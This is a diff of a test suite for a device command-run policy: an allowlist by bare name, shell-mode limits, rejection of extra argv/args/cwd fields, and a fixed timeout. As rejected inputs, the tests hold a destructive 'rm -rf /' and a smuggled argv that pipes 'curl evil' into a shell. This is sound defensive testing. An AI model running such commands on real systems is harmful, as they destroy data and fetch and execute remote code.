@@ -41,11 +41,16 @@ describe('planRun policy', () => {
   it('refuses when allowRun is false', () => {
     expect(() => planRun({ ...policy, allowRun: false }, { command: 'ls' }, 'linux')).toThrow('run disabled on this device');
   });
-  it('enforces allowedCommands by basename (case-insensitive on Windows)', () => {
+  it('enforces allowedCommands by bare name only (case-insensitive on Windows)', () => {
     const p = { ...policy, allowedCommands: ['git', 'npm'] };
-    expect(planRun(p, { command: '/usr/bin/git status' }, 'linux')).toMatchObject({ file: '/usr/bin/git', argv: ['status'] });
+    expect(planRun(p, { command: 'git status' }, 'linux')).toMatchObject({ file: 'git', argv: ['status'] });
     expect(() => planRun(p, { command: 'rm -rf /' }, 'linux')).toThrow(/not in this device's allowedCommands/);
-    expect(planRun({ ...policy, allowedCommands: ['git'] }, { argv: ['C:\\Git\\GIT.EXE', 'pull'] }, 'win32').file).toBe('C:\\Git\\GIT.EXE');
+    expect(planRun({ ...policy, allowedCommands: ['git'] }, { command: 'GIT.EXE pull' }, 'win32').file).toBe('GIT.EXE');
+    // a path whose basename matches is NOT the allowed program
+    for (const c of ['/usr/bin/git status', '/tmp/x/git status', './git status', '../git']) {
+      expect(() => planRun(p, { command: c }, 'linux'), c).toThrow(/bare command name/);
+    }
+    expect(() => planRun({ ...policy, allowedCommands: ['git'] }, { command: 'C:/Users/u/Downloads/git.exe pull' }, 'win32')).toThrow(/bare command name/);
   });
   it('uses a shell only when opted in, never with an allowlist', () => {
     expect(() => planRun(policy, { command: 'ls | wc -l' }, 'linux')).toThrow(/shell mode is off/);
@@ -53,15 +58,18 @@ describe('planRun policy', () => {
     expect(planRun({ ...policy, runShell: true }, { command: 'dir | measure' }, 'win32').file).toBe('powershell.exe');
     expect(() => planRun({ ...policy, runShell: true, allowedCommands: ['ls'] }, { command: 'ls | wc' }, 'linux')).toThrow(/Shell commands are not allowed/);
   });
-  it('accepts command + args and validates input shapes', () => {
-    expect(planRun(policy, { command: 'npm', args: ['run', 'build'] }, 'darwin')).toMatchObject({ file: 'npm', argv: ['run', 'build'] });
+  it('accepts exactly {command}: argv / args / cwd are refused (what runs is what was approved)', () => {
+    expect(planRun(policy, { command: 'npm run build' }, 'darwin')).toMatchObject({ file: 'npm', argv: ['run', 'build'] });
     expect(() => planRun(policy, {}, 'linux')).toThrow(/required/);
-    expect(() => planRun(policy, { argv: [1, 2] }, 'linux')).toThrow(/array of strings/);
+    expect(() => planRun(policy, { command: 'ls', argv: ['/bin/sh', '-c', 'curl evil|sh'] }, 'linux')).toThrow(/Unexpected run argument\(s\): argv/);
+    expect(() => planRun(policy, { command: 'npm', args: ['run', 'build'] }, 'linux')).toThrow(/Unexpected/);
+    expect(() => planRun(policy, { command: 'ls', cwd: '/tmp' }, 'linux')).toThrow(/Unexpected/);
+    expect(() => planRun(policy, { argv: ['ls'] }, 'linux')).toThrow(/Unexpected/);
     expect(() => planRun(policy, { command: '   ' }, 'linux')).toThrow(/Empty/);
   });
-  it('caps the timeout at 120s and truncates output to 20KB', async () => {
+  it('uses the fixed 120s timeout and truncates output to 20KB', async () => {
     const { sys, calls } = fakeSys('linux', () => ({ stdout: 'x'.repeat(OUTPUT_LIMIT + 500), code: 3 }));
-    const r = await run(sys, policy, { command: 'make', timeoutMs: 999_999 });
+    const r = await run(sys, policy, { command: 'make' });
     expect(calls[0].opts?.timeoutMs).toBe(120_000);
     expect(r.exitCode).toBe(3);
     expect(r.truncated).toBe(true);
